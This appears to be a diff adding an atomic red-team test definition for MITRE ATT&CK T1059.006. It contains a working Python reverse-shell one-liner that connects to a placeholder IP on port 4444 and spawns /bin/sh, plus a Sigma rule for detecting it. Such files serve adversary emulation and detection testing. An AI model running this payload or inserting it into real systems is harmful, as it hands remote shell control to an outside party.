@@ -1,0 +1,38 @@
+id: "T1059.006"
+name: "Linux Python Reverse Shell"
+tactic: "execution"
+platform: "linux"
+description: "Establish a reverse shell using Python socket module"
+mitre_attack:
+  tactic: "Execution"
+  tactic_id: "TA0002"
+  technique: "Command and Scripting Interpreter"
+  subtechnique: "Python"
+atomic_tests:
+  - name: "Python3 Reverse Shell"
+    command: "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"198.51.100.10\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'"
+    cleanup: null
+    elevation_required: false
+    supported_platforms:
+      - "linux"
+detection:
+  sigma_rule: |
+    title: Python Reverse Shell
+    logsource:
+      category: process_creation
+      product: linux
+    detection:
+      selection:
+        Image|endswith:
+          - '/python'
+          - '/python3'
+        CommandLine|contains|all:
+          - 'socket'
+          - 'connect'
+          - 'dup2'
+      condition: selection
+  expected_logs:
+    - source: "auditd"
+      event_id: null
+      description: "Python process with socket and subprocess usage"
+risk_level: "High"
